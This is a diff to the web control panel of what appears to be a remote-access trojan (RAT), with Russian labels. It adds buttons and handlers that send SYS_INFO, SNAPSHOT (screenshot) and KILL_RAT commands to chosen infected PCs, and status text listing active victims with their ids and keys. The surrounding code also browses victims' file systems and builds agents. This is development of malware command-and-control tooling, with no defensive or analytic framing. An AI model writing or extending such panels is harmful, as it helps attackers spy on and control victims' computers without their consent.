@@ -326,9 +326,16 @@
         <div id="fsBox" class="log-box"></div>
       </section>
 
-      <!-- 10. Панель (пустая) -->
+      <!-- 10. Панель (старый блок управления без админки) -->
       <section id="tab-10" class="card">
         <div>10. Панель</div>
+        <div class="row-btns">
+          <button id="panelRefreshBtn">Обновить ПК</button>
+          <button id="panelSysInfoBtn">Инфо о ПК</button>
+          <button id="panelSnapshotBtn">Скриншот</button>
+          <button id="panelKillRatBtn" class="danger">Выгрузить агента</button>
+        </div>
+        <div id="panelStatusBox" class="log-box">Панель готова к работе. Выберите ПК сверху.</div>
       </section>
 
       <!-- 11. Билд -->
@@ -476,6 +483,8 @@
         const data = await res.json();
         if (!res.ok || !data.ok) {
           appendLog(`Ошибка ${action}: ${data.error || res.status}`);
+        } else {
+          document.getElementById("panelStatusBox").textContent = `Команда ${action} отправлена на ${targetId}`;
         }
       } catch (e) {
         appendLog(`Ошибка сети: ${e.message}`);
@@ -508,9 +517,12 @@
         if (targets.length > 0) {
           st.textContent = `Online (${targets.length})`;
           st.style.color = "#6ef0a4";
+          document.getElementById("panelStatusBox").textContent =
+            "Активные ПК:\n" + targets.map((t) => `- ${t.name || t.id} (${t.id}) [${t.key || ""}]`).join("\n");
         } else {
           st.textContent = "Disconnect";
           st.style.color = "#ff8b8f";
+          document.getElementById("panelStatusBox").textContent = "Активных ПК нет.";
         }
       } catch (e) {}
     }
@@ -803,6 +815,12 @@
       const parent = cur ? cur.replace(/[\\/]+$/, "").split(/[\\/]/).slice(0, -1).join("\\") : "";
       sendCommand("FS_LIST", { path: parent });
     };
+
+    document.getElementById("panelRefreshBtn").onclick = refreshTargets;
+    document.getElementById("panelSysInfoBtn").onclick = () => sendCommand("SYS_INFO");
+    document.getElementById("panelSnapshotBtn").onclick = () => sendCommand("SNAPSHOT");
+    document.getElementById("panelKillRatBtn").onclick = () => sendCommand("KILL_RAT");
+
     document.getElementById("clearLogsBtn").onclick = () => { document.getElementById("logsBox").textContent = ""; };
 
     async function triggerBuild(downloadScriptOnly) {
